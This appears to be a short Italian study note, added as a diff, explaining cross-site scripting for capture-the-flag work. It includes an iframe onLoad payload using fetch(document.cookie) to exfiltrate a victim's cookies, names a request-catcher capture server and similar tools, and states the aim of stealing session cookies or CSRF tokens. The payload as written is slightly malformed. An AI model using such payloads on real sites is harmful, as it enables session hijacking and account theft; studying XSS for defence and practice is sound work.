@@ -1,0 +1,35 @@
+================================================================================
+XSS - CROSS-SITE SCRIPTING
+================================================================================
+
+1. CONCETTO
+--------------------------------------------------------------------------------
+  Iniezione di codice JavaScript in pagine web visualizzate da altri utenti.
+  Sfrutta la mancanza di sanitizzazione dell'input.
+
+
+2. ESEMPIO PAYLOAD (IFRAME)
+--------------------------------------------------------------------------------
+  <iframe onLoad="<script>fetch(document.cookie)</script>">
+
+  Quando la vittima carica la pagina:
+    - Lo script esegue fetch(document.cookie)
+    - I cookie vengono inviati a un server controllato dall'attaccante
+
+
+3. EXFILTRAZIONE DATI
+--------------------------------------------------------------------------------
+  Server di cattura: https://prova.requestcatcher.com/
+
+  Il fetch invia i cookie dell'utente al server dell'attaccante.
+  Tool simili: RequestCatcher, webhook.site, ngrok.
+
+
+4. CONTESTO CTF
+--------------------------------------------------------------------------------
+  Payload tipici testano:
+    - Reflected XSS (parametro URL riflesso nella pagina)
+    - Stored XSS (payload salvato nel DB)
+    - DOM-based XSS (manipolazione DOM lato client)
+
+  Obiettivo comune: rubare cookie di sessione o token CSRF.
